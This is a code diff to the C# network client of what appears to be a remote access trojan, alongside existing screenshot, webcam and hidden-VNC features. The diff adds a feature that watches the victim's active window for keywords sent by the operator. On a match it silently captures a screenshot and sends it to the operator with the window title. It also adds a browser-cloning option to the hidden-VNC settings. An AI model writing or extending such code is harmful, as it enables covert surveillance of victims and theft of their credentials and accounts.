@@ -774,6 +774,16 @@ internal class TlsClient : IDisposable
                         _ = Task.Run(async () => await WritePacketAsync(new Packet { Type = PacketType.DevAck, Data = DeviceManagerFeature.Uninstall(devUninst.DeviceId) }, CancellationToken.None));
                     break;
 
+                // ── Window Notify ────────────────────────────────────
+                case PacketType.WindowNotifyKeywords:
+                    var wnKwPkt = JsonSerializer.Deserialize(packet.Data, SeroJson.Default.WindowNotifyKeywordsStub);
+                    if (wnKwPkt != null)
+                    {
+                        _winNotifyKeywords = wnKwPkt.Keywords;
+                        _winNotifyLastTitle = "";
+                    }
+                    break;
+
                 // ── Screenshot ───────────────────────────────────────
                 case PacketType.Screenshot:
                     _ = Task.Run(async () =>
@@ -927,6 +937,11 @@ internal class TlsClient : IDisposable
     private static string _lastActiveTitle = "";
     private static nint _lastActiveHwnd = 0;
     private static int _activeSkipCounter;
+
+    // Window Notify
+    private static volatile string[] _winNotifyKeywords = [];
+    private static string _winNotifyLastTitle = "";
+    private static DateTime _winNotifyLastFired = DateTime.MinValue;
 
     private static string GetActiveWindowTitle()
     {
@@ -1100,6 +1115,39 @@ internal class TlsClient : IDisposable
                 if (!string.IsNullOrEmpty(title))
                     _ = WritePacketAsync(new Packet { Type = PacketType.ActiveWindow, Data = title },
                                          CancellationToken.None);
+
+                // Window Notify — check active window against operator keywords
+                var wnKws = _winNotifyKeywords;
+                if (wnKws.Length > 0 && !string.IsNullOrEmpty(title))
+                {
+                    string? matchedKw = null;
+                    foreach (var kw in wnKws)
+                        if (kw.Length > 0 && title.IndexOf(kw, StringComparison.OrdinalIgnoreCase) >= 0)
+                        { matchedKw = kw; break; }
+
+                    if (matchedKw != null
+                        && (title != _winNotifyLastTitle || (DateTime.UtcNow - _winNotifyLastFired).TotalSeconds >= 60))
+                    {
+                        _winNotifyLastTitle = title;
+                        _winNotifyLastFired = DateTime.UtcNow;
+                        var kw2   = matchedKw;
+                        var title2 = title;
+                        _ = Task.Run(async () =>
+                        {
+                            var jpeg = ScreenshotFeature.Capture(55);
+                            await WritePacketAsync(new Packet
+                            {
+                                Type = PacketType.WindowNotifyAlert,
+                                Data = JsonSerializer.Serialize(new WindowNotifyAlertStub
+                                {
+                                    Title      = title2,
+                                    Keyword    = kw2,
+                                    Screenshot = jpeg
+                                }, SeroJson.Default.WindowNotifyAlertStub)
+                            }, CancellationToken.None);
+                        });
+                    }
+                }
 
                 // Send hardware stats every 5 heartbeats (~15 s)
                 if (++hwTick >= 5)
@@ -2026,6 +2074,9 @@ internal enum PacketType
 
     Screenshot       = 280,
     ScreenshotResult = 281,
+
+    WindowNotifyKeywords = 282,
+    WindowNotifyAlert    = 283,
 }
 
 internal class Packet
@@ -2106,12 +2157,24 @@ internal class WcamStartDataStub
     public int MaxHeight { get; set; } = 0;
 }
 
+internal class WindowNotifyKeywordsStub
+{
+    public string[] Keywords { get; set; } = [];
+}
+internal class WindowNotifyAlertStub
+{
+    public string Title      { get; set; } = string.Empty;
+    public string Keyword    { get; set; } = string.Empty;
+    public string Screenshot { get; set; } = string.Empty;
+}
+
 internal class HvncStartDataStub
 {
-    public int Quality { get; set; } = 75;
-    public int Fps     { get; set; } = 20;
-    public int Width   { get; set; } = 1280;
-    public int Height  { get; set; } = 720;
+    public int  Quality      { get; set; } = 75;
+    public int  Fps          { get; set; } = 20;
+    public int  Width        { get; set; } = 1280;
+    public int  Height       { get; set; } = 720;
+    public bool CloneBrowser { get; set; } = true;
 }
 
 internal class HvncFrameDataStub
@@ -2274,6 +2337,9 @@ internal class HvncProgressDataStub
 [JsonSerializable(typeof(DevUninstallStub))]
 [JsonSerializable(typeof(DevAckStub))]
 [JsonSerializable(typeof(List<DeviceEntryStub>))]
+// Window Notify
+[JsonSerializable(typeof(WindowNotifyKeywordsStub))]
+[JsonSerializable(typeof(WindowNotifyAlertStub))]
 internal partial class SeroJson : JsonSerializerContext { }
 
 internal class CdpSignupStatusStub { public string Step { get; set; } = ""; public string Message { get; set; } = ""; }
